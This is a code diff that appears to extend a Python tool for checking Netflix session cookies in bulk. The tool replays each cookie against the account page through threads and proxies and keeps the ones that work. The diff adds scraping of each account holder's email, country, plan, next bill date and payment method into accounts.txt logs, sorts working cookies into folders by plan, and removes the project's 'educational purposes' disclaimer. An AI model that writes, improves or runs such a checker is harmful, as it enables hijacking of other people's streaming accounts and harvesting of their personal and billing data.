@@ -14,6 +14,12 @@ from bs4 import BeautifulSoup
 from colorama import init, Fore, Style
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from threading import Lock
+from cookie_parser import (
+    load_cookie_targets,
+    get_plan_folder,
+    extract_account_info,
+    format_cookie_filename,
+)
 
 # ─────────────────────────────────────────────────────────────────────────────
 # Init
@@ -48,6 +54,8 @@ email = None
 info = None
 extra_members = None
 country = None
+next_bill = None
+payment = None
 
 lock = Lock()
 num_threads = 10  # Define the maximum number of threads here
@@ -73,38 +81,6 @@ seen_cookie_fingerprints: set[str] = set()
 # ─────────────────────────────────────────────────────────────────────────────
 # Extraction helpers
 # ─────────────────────────────────────────────────────────────────────────────
-
-def decode_hex_escapes(s: str) -> str:
-    """Decode \\xNN and \\uNNNN escape sequences safely."""
-    if not s:
-        return s
-    s = re.sub(r'\\x([0-9A-Fa-f]{2})', lambda m: chr(int(m.group(1), 16)), s)
-    s = re.sub(r'\\u([0-9A-Fa-f]{4})', lambda m: chr(int(m.group(1), 16)), s)
-    return s
-
-
-def extract_info(response_text: str) -> dict:
-    """
-    Pull plan, email, and country directly from the embedded
-    reactContext JSON blob that Netflix inlines in every page.
-    """
-    patterns = {
-        # "localizedPlanName":{"fieldType":"String","value":"Standard"}
-        "localizedPlanName": (
-            r'"localizedPlanName"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,'
-            r'\s*"value"\s*:\s*"([^"]+)"'
-        ),
-        # "emailAddress":"user\x40gmail.com"
-        "emailAddress": r'"emailAddress"\s*:\s*"([^"]+)"',
-        # "countryOfSignup":"BE"
-        "countryOfSignup": r'"countryOfSignup"\s*:\s*"([^"]+)"',
-    }
-    result = {}
-    for key, pat in patterns.items():
-        m = re.search(pat, response_text)
-        result[key] = decode_hex_escapes(m.group(1)) if m else None
-    return result
-
 
 def load_cookies_from_json(path: str) -> list:
     with open(path, "r", encoding="utf-8") as f:
@@ -137,16 +113,17 @@ def load_cookie_fingerprints(folder: str) -> set[str]:
     if not os.path.isdir(folder):
         return fingerprints
 
-    for filename in os.listdir(folder):
-        path = os.path.join(folder, filename)
-        if not os.path.isfile(path):
-            continue
-        try:
-            fingerprint = cookie_fingerprint(load_cookies_from_json(path))
-            if fingerprint:
-                fingerprints.add(fingerprint)
-        except Exception:
-            pass
+    for root, _, files in os.walk(folder):
+        for filename in files:
+            if not filename.lower().endswith(".json"):
+                continue
+            path = os.path.join(root, filename)
+            try:
+                fingerprint = cookie_fingerprint(load_cookies_from_json(path))
+                if fingerprint:
+                    fingerprints.add(fingerprint)
+            except Exception:
+                pass
     return fingerprints
 
 
@@ -345,7 +322,7 @@ def setup_proxies():
 
 def open_webpage_with_cookies(session, link: str, json_cookies: list, filename: str) -> bool:
     global working_cookies, expired_cookies, plan, email, duplicate_cookies
-    global info, extra_memberships, extra_members, country
+    global info, extra_memberships, extra_members, country, next_bill, payment
 
     session.cookies.clear()
     session.trust_env = False
@@ -390,8 +367,14 @@ def open_webpage_with_cookies(session, link: str, json_cookies: list, filename: 
                 return False
 
             content = response.text
-            info = extract_info(content)
             soup = BeautifulSoup(content, "lxml")
+            info = extract_account_info(content, soup)
+
+            plan = info["plan"]
+            email = info["email"]
+            country = info["country"]
+            next_bill = info["next_bill"]
+            payment = info["payment"]
 
             # Extra-membership probe
             em_resp = session.get(
@@ -405,30 +388,6 @@ def open_webpage_with_cookies(session, link: str, json_cookies: list, filename: 
                 extra_members = True
             else:
                 extra_members = False
-
-            # ── Plan ──────────────────────────────────────────────────────
-            raw_plan = info.get("localizedPlanName")
-            if raw_plan:
-                plan = raw_plan.replace("miembro\xa0extra", "(Shared Extra Member)")
-            else:
-                page_text = soup.get_text()
-                for candidate in ("Premium", "Standard", "Basic"):
-                    if candidate in page_text:
-                        plan = candidate
-                        break
-                else:
-                    plan = "Unknown"
-
-            # ── Email ─────────────────────────────────────────────────────
-            raw_email = info.get("emailAddress")
-            if raw_email:
-                email = raw_email
-            else:
-                el = soup.select_one(".account-section-email")
-                email = el.text.strip() if el else "Unknown"
-
-            # ── Country ───────────────────────────────────────────────────
-            country = info.get("countryOfSignup") or "Unknown"
 
             os.makedirs(working_cookies_path, exist_ok=True)
             return True
@@ -455,40 +414,30 @@ def open_webpage_with_cookies(session, link: str, json_cookies: list, filename: 
     return False
 
 
-def process_cookie_file(filename: str):
+total_target_count = 0
+
+
+def process_cookie_target(target: tuple):
     global duplicate_cookies, working_cookies, exceptions, extra_memberships
 
-    filepath = os.path.join("json_cookies", filename)
-    if not os.path.isfile(filepath):
-        return
-
+    filename, cookies = target
     url = "https://www.netflix.com/YourAccount"
     try:
-        cookies = load_cookies_from_json(filepath)
         fingerprint = cookie_fingerprint(cookies)
         with requests.Session() as session:
             if open_webpage_with_cookies(session, url, cookies, filename):
-                meta = {
-                    "_comment": "Cookie checked by https://github.com/matheeshapathirana/Netflix-cookie-checker",
-                    "Credits": "Matheesha Pathirana",
-                    "Discord Server": "https://discord.gg/RSCdKeKB5X",
-                    "Special Thanks": "To all contributors who have helped improve this project",
-                    "Disclaimer": "This project is for educational purposes only.",
-                    "Support": "Star the project on GitHub or contribute to keep it alive!",
-                }
-                cookies.append(meta)
+                out_name = format_cookie_filename(country, email, plan, next_bill, payment, extra_members)
 
-                # Sanitize email for use in filename
-                safe_email = re.sub(r'[<>:"/\\|?*]', '_', email or "unknown")
-                suffix = " - Extra Membership" if extra_members else ""
-                out_name = f"[{country}] [{safe_email}] - {plan}{suffix}.json"
-                out_path = os.path.join(working_cookies_path, out_name)
+                plan_folder = get_plan_folder(plan)
+                plan_dir = os.path.join(working_cookies_path, plan_folder)
+                os.makedirs(plan_dir, exist_ok=True)
+                out_path = os.path.join(plan_dir, out_name)
 
                 with lock:
                     if (fingerprint and fingerprint in seen_cookie_fingerprints) or os.path.isfile(out_path):
                         print(
                             Fore.YELLOW
-                            + f"[⚠️] Duplicate — {filename} | Plan: {plan} | Email: {email}"
+                            + f"[!] Duplicate — {filename} | Plan: {plan} | Email: {email}"
                             + Fore.RESET
                         )
                         duplicate_cookies += 1
@@ -498,30 +447,40 @@ def process_cookie_file(filename: str):
                         if fingerprint:
                             seen_cookie_fingerprints.add(fingerprint)
                         working_cookies += 1
+
+                        # Ghi thong tin chi tiet tai khoan vao accounts.txt
+                        log_entry = (
+                            f"Email: {email}\n"
+                            f"Country: {country}\n"
+                            f"Plan: {plan}\n"
+                            f"Next Bill: {next_bill}\n"
+                            f"Payment: {payment}\n"
+                            f"Extra Member: {extra_members}\n"
+                            f"File: {out_name}\n"
+                            f"------------------------------------------------------------\n"
+                        )
+                        for log_target in (os.path.join(working_cookies_path, "accounts.txt"), os.path.join(plan_dir, "accounts.txt")):
+                            try:
+                                with open(log_target, "a", encoding="utf-8") as af:
+                                    af.write(log_entry)
+                            except Exception:
+                                pass
+
                         proxy_tag = (
                             f" | Proxy: {session.proxies.get('http', 'n/a')}"
                             if USE_PROXY else ""
                         )
                         print(
                             Fore.GREEN
-                            + f"[✔️] Working — [{country}] {filename} | "
-                            + f"Plan: {plan} | Email: {email} | "
+                            + f"[+] Working — [{country}] [{plan_folder}] {filename} | "
+                            + f"Plan: {plan} | Email: {email} | Next Bill: {next_bill} | Payment: {payment} | "
                             + f"Extra: {extra_members}{proxy_tag}"
                             + Fore.RESET
                         )
 
-    except json.decoder.JSONDecodeError:
-        with lock:
-            print(
-                Fore.RED
-                + f"[⚠️] Invalid JSON — use cookie_converter.py to fix ({filename})"
-                + Fore.RESET
-            )
-            exceptions += 1
-
     except Exception as e:
         with lock:
-            print(Fore.RED + f"[⚠️] Error: {e!s} — {filename}" + Fore.RESET)
+            print(Fore.RED + f"[!] Error: {e!s} — {filename}" + Fore.RESET)
             exceptions += 1
 
 
@@ -530,38 +489,51 @@ def process_cookie_file(filename: str):
 # ─────────────────────────────────────────────────────────────────────────────
 
 def main():
-    global seen_cookie_fingerprints
+    global seen_cookie_fingerprints, total_target_count
 
     # 1. Proxy setup (ask, file-pick, validate) before any checking starts
     setup_proxies()
 
-    # 2. Verify cookie directory
-    cookie_dir = "json_cookies"
-    if not os.path.isdir(cookie_dir):
+    # 2. Xac dinh nguon cookies (ho tro json_cookies, cookies hoac file txt/json don le)
+    cookie_source = "json_cookies"
+    targets = []
+    if os.path.exists(cookie_source):
+        targets = load_cookie_targets(cookie_source)
+
+    if not targets and os.path.exists("cookies"):
+        cookie_source = "cookies"
+        targets = load_cookie_targets(cookie_source)
+
+    if not targets:
+        root = tk.Tk()
+        root.withdraw()
+        root.attributes("-topmost", True)
+        selected = filedialog.askdirectory(title="Select cookies folder")
+        if not selected:
+            selected = filedialog.askopenfilename(
+                title="Select cookie file",
+                filetypes=[("Cookie files", "*.txt *.json"), ("All files", "*.*")]
+            )
+        root.destroy()
+        if selected:
+            cookie_source = selected
+            targets = load_cookie_targets(cookie_source)
+
+    if not targets:
         print(
             Fore.RED
-            + "[⚠️] 'json_cookies' directory not found.\n"
-            + "     Create it and place your JSON cookies inside, then re-run."
+            + "[!] No valid cookies found. Please check your cookie files."
             + Fore.RESET
         )
         sys.exit(1)
 
-    files = [f for f in os.listdir(cookie_dir) if os.path.isfile(os.path.join(cookie_dir, f))]
-    if not files:
-        print(
-            Fore.RED
-            + "[⚠️] 'json_cookies' is empty.\n"
-            + "     Use cookie_converter.py to convert your cookies first."
-            + Fore.RESET
-        )
-        sys.exit(1)
-
+    total_target_count = len(targets)
     seen_cookie_fingerprints = load_cookie_fingerprints(working_cookies_path)
 
     if os.path.isdir(working_cookies_path):
         print(
             Fore.YELLOW
-            + "[ℹ️]  'working_cookies' already exists — new results will be appended.\n"
+            + "[*] 'working_cookies' already exists — new results will be appended.\n"
             + Fore.RESET
         )
 
@@ -570,14 +542,14 @@ def main():
     )
     print(
         Fore.CYAN
-        + f"[🚀] Starting — {len(files)} cookie(s) | "
+        + f"[*] Starting — {len(targets)} cookie(s) from '{cookie_source}' | "
         + f"threads: {num_threads} | proxy: {proxy_info}\n"
         + Fore.RESET
     )
 
     # 3. Run checker
     with ThreadPoolExecutor(max_workers=num_threads) as executor:
-        executor.map(process_cookie_file, files)
+        executor.map(process_cookie_target, targets)
 
 
 try:
@@ -585,8 +557,7 @@ try:
     end = time.time()
     elapsed = round(end - start)
 
-    cookie_dir = "json_cookies"
-    total = len(os.listdir(cookie_dir)) if os.path.isdir(cookie_dir) else 0
+    total = total_target_count
     proxy_summary = (
         f"Yes ({len(valid_proxies)} live)" if USE_PROXY else "No"
     )
